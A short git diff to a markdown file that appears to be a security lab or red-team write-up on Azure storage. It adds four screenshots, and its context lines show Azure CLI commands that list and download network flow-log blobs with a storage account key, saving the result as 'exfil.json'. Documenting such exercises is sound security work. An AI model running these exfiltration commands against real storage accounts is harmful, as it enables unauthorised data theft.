@@ -154,6 +154,14 @@ az storage blob list --container-name insights-logs-flowlogflowevent --account-n
 `az storage blob download --account-name vzitnpk20vegzsa --account-key $DIRECT_KEY$ --container-name insights-logs-flowlogflowevent --name "flowLogResourceID=/CBB7F067-23BA-4247-B995-6E6848E0EEC3_NETWORKWATCHERRG/NETWORKWATCHER_EASTUS2_VZ-IT-NP-K20V-DEV-EASTUS2-VNET-FLOWLOG/y=2026/m=04/d=08/h=07/m=00/macAddress=000D3A02D3E9/PT1H.json" --file exfil.json`
 
 
+<img width="543" height="185" alt="image" src="https://github.com/user-attachments/assets/faecc9d8-4cef-44eb-9bcf-53cce480fb52" />
+
+<img width="1400" height="320" alt="image" src="https://github.com/user-attachments/assets/dea4a829-c015-4d9a-87ba-98108732a06e" />
+
+<img width="1868" height="807" alt="image" src="https://github.com/user-attachments/assets/8a44223e-cc0c-4757-8395-b4f4f3dd4a1d" />
+
+<img width="907" height="885" alt="image" src="https://github.com/user-attachments/assets/47f7cdac-f72d-4be0-b833-3876cc191d4d" />
+
 
 
 
